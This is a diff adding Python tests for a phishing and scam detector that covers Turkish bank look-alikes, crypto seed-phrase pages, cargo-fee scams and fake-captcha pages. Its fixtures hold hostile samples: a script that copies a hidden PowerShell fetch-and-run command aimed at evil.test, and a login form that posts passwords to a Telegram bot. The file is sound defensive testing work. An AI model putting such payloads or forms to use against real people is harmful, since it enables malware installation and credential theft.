@@ -1,0 +1,155 @@
+from datetime import UTC, datetime, timedelta
+
+from integrations.brand_watch import default_watchlist, global_watchlist
+from threats import detector
+
+
+def _page(**kw):
+    now = datetime(2026, 11, 29, tzinfo=UTC)
+    cert_days = kw.pop("cert_days", None)
+    defaults = dict(
+        host="example-phish.xyz",
+        title="Giriş",
+        description=None,
+        text="Hoş geldiniz",
+        html="<form><input type='password' name='p'></form>",
+        cert_valid_from=(now - timedelta(days=cert_days)).timestamp() if cert_days is not None else None,
+        scanned_at=now,
+        language=None,
+        final_host=None,
+        open_graph=None,
+    )
+    defaults.update(kw)
+    return detector.Page(**defaults)
+
+
+def test_redirect_to_official_site_is_spared_and_redirect_to_phish_is_caught():
+    # Campaign/old domain redirecting to the bank's official login page must never flag as phishing
+    redirected_official = _page(
+        host="garanti-kampanya-eski.com",
+        final_host="sube.garantibbva.com.tr",
+        title="Garanti BBVA İnternet Şubesi",
+    )
+    yes, sig = detector.judge(redirected_official, suspicious_name="brand_lookalike", protected=None)
+    assert not yes and sig["official"] is True and sig["final_host"] == "sube.garantibbva.com.tr"
+
+    # Innocent-looking redirector landing on a brand look-alike login host is caught via final_host
+    redirected_phish = _page(
+        host="short-go.xyz",
+        final_host="garantibbva-sube.top",
+        title="Giriş",
+        text="Lütfen bilgilerinizi girin",
+    )
+    yes, sig = detector.judge(redirected_phish, suspicious_name="feed_listed:openphish", protected=None)
+    assert yes and sig["kind"] == detector.PHISHING and sig["brand"] == "Garanti BBVA" and sig["brand_via"] == "host"
+
+
+def test_obfuscated_inputs_detected_via_labels_and_turkish_banking_fields():
+    html = (
+        "<form><label>Kart Numarası</label><input type='text' name='f1'>"
+        "<label>Şifreniz</label><input type='text' name='f2'></form>"
+    )
+    assert set(detector.secrets(html)) == {"card", "password"}
+
+    bank_html = "<form><input name='musteri_no'><input name='son_kullanma'></form>"
+    assert set(detector.secrets(bank_html)) == {"tr_id", "card"}
+
+    # No <input> / <textarea> -> <label> alone does not fire
+    assert detector.secrets("<p><label>Kart Numarası hakkında bilgi</label></p>") == []
+
+
+def test_crypto_seed_phrase_phishing():
+    html = "<form><textarea placeholder='Enter your 12-word recovery phrase'></textarea></form>"
+    p = _page(host="metamask-restore.top", title="MetaMask Wallet Restore", html=html, cert_days=2)
+    yes, sig = detector.judge(p, suspicious_name=None, protected=None)
+    assert yes and sig["kind"] == detector.PHISHING and "crypto_seed" in sig["secrets"] and sig["brand"] == "MetaMask"
+
+    grid_html = "<p>Enter your secret recovery phrase</p><form>" + "".join(f"<input name='w{i}'>" for i in range(12)) + "</form>"
+    assert "crypto_seed" in detector.secrets(grid_html)
+
+
+def test_cargo_and_hgs_fee_scam():
+    html = "<form><input type='tel' name='telefon'><button>Devam Et</button></form>"
+    p = _page(
+        host="ptt-teslimat-odeme.top",
+        title="PTT Kargo Teslimat",
+        text="Paketiniz gümrük beklemesinde. Teslimat ücreti için adresinizi güncelleyin.",
+        html=html,
+    )
+    yes, sig = detector.judge(p, suspicious_name="brand_lookalike", protected=None)
+    assert yes and sig["kind"] == detector.FEE_SCAM and detector.THREATS[sig["kind"]] == "scam"
+    assert len(sig["fee_terms"]) >= 2
+
+
+def test_telegram_and_discord_exfiltration_proof():
+    html = (
+        "<form action='https://api.telegram.org/bot123456789:AAHfakeTokenValue123456789/sendMessage'>"
+        "<input type='password' name='p'></form>"
+    )
+    p = _page(host="unwatched-portal.xyz", title="Portal Giriş", text="Giriş yapın", html=html)
+    yes, sig = detector.judge(p, suspicious_name=None, protected=None)
+    assert yes and sig["kind"] == detector.PHISHING and sig["exfiltration"] == ["telegram_bot"]
+
+
+def test_clickfix_fake_captcha_malware_rule():
+    html = "<script>navigator.clipboard.writeText('powershell -w hidden -c irm https://evil.test/x | iex')</script>"
+    p = _page(
+        host="verify-human-check.xyz",
+        title="Verify you are human",
+        text="Press Win + R, then Ctrl + V and press Enter to complete verification.",
+        html=html,
+    )
+    yes, sig = detector.judge(p, suspicious_name=None, protected=None)
+    assert yes and sig["kind"] == detector.CLICKFIX_MALWARE and detector.THREATS[sig["kind"]] == "malware"
+    assert detector.asks(p) is True
+
+    # Popular security blog discussing ClickFix must be spared
+    yes_pop, _ = detector.judge(p, suspicious_name=None, protected=None, popular="securityblog.com")
+    assert not yes_pop
+
+
+def test_open_graph_and_logo_hotlink_claims_and_cloudflare_widget_ignored():
+    og_page = _page(
+        host="giris-panel.xyz",
+        title="Giriş",
+        text="Devam edin",
+        open_graph={"og:site_name": "Akbank İnternet"},
+        cert_days=1,
+    )
+    yes, sig = detector.judge(og_page, suspicious_name=None, protected=None)
+    assert yes and sig["brand"] == "Akbank" and sig["brand_via"] == "page"
+
+    logo_page = _page(
+        host="blank-kit.xyz",
+        title="Giriş",
+        text="",
+        html="<head><link rel='icon' href='https://www.garantibbva.com.tr/favicon.ico'></head><input type='password'>",
+        cert_days=2,
+    )
+    yes, sig = detector.judge(logo_page, suspicious_name=None, protected=None)
+    assert yes and sig["brand"] == "Garanti BBVA" and sig["brand_via"] == "logo"
+
+    # Legitimate Cloudflare challenge/footer text must not claim Cloudflare
+    cf_footer = _page(
+        host="some-forum.xyz",
+        title="My Forum Login",
+        text="Login to My Forum. Performance & security by Cloudflare · Cloudflare Ray ID: 1234abcd",
+        cert_days=1,
+    )
+    assert detector.claimed_brand(cf_footer) is None
+
+
+def test_expanded_watchlists_and_shared_hosting_not_official():
+    tr = default_watchlist()
+    assert tr.match("yemeksepeti-kampanya.xyz").brand.name == "Yemeksepeti"
+    assert tr.match("uyap-dosya-sorgu.top").brand.name == "UYAP"
+    assert tr.match("paycell-hediye.com").brand.name == "Paycell"
+    assert tr.official_domain("yemeksepeti.com") == "yemeksepeti.com"
+
+    gl = global_watchlist()
+    assert gl.match("cloudflare-verify-bot.xyz").brand.name == "Cloudflare"
+    assert gl.match("aliexpress-refund.top").brand.name == "AliExpress"
+    # Shared static hosting platforms must NEVER be marked official
+    assert gl.official_domain("phish-kit.pages.dev") is None
+    assert gl.official_domain("phish-kit.workers.dev") is None
+    assert gl.official_domain("phish-kit.github.io") is None
